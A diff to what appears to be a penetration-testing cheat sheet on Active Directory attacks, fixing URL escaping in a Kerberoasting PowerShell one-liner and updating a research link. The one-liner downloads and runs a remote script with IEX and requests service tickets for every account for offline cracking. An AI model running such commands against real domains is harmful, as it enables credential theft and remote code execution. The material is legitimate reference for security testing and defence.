@@ -353,7 +353,7 @@ Kerberoasting
     * Single target
       * \>powershell Add-Tpe -AssemblyName System.IdentityModel; New-Object System.IdentityModel.Tokens.KerberosRequestorSecurityToken -ArguementList “HTTP/\[hostname].\[domain].local”
     * All User tickets
-      * \>powershell Add-Tpe -AssemblyName System.IdentityModel; IEX (New-Object Net.WebClient).DownloadString("https://githubusercontent.com/nidem/kerberoast/master/GetUserSPNs.ps1") | ForEach-Object {try{New-Object System.IdentityModel.Tokens.KerberosRequestorSecurityToken -ArguementList $\_.ServicePrincipalName}catch{}
+      * \>powershell Add-Tpe -AssemblyName System.IdentityModel; IEX (New-Object Net.WebClient).DownloadString("https\://githubusercontent\.com/nidem/kerberoast/master/GetUserSPNs.ps1") | ForEach-Object {try{New-Object System.IdentityModel.Tokens.KerberosRequestorSecurityToken -ArguementList $\_.ServicePrincipalName}catch{}
     * &#x20;And the powersploit tool to automate this!
       * [https://powersploit.readthedocs.io/en/latest/Recon/Invoke-Kerberoast/](https://powersploit.readthedocs.io/en/latest/Recon/Invoke-Kerberoast/)
     * Now we have our tickets imported into memory and we need to extract them.
@@ -564,7 +564,7 @@ Overpass the Hash
 
 {% tab title="LAPS" %}
 * [Exploiting Weak Active Directory Permissions With Powersploit](https://blog.stealthbits.com/exploiting-weak-active-directory-permissions-with-powersploit/)
-* [Escalating privileges with ACLs in Active Directory](https://blog.fox-it.com/2018/04/26/escalating-privileges-with-acls-in-active-directory/)
+* [Escalating privileges with ACLs in Active Directory](https://www.fox-it.com/be-en/research/escalating-privileges-with-acls-in-active-directory/)
 * [BloodHound 1.3 – The ACL Attack Path Update](https://wald0.com/?p=112)
 * [Scanning for Active Directory Privileges & Privileged Accounts](https://adsecurity.org/?p=3658)
 * [Active Directory Access Control List – Attacks and Defense](https://techcommunity.microsoft.com/t5/Enterprise-Mobility-Security/Active-Directory-Access-Control-List-8211-Attacks-and-Defense/ba-p/250315)
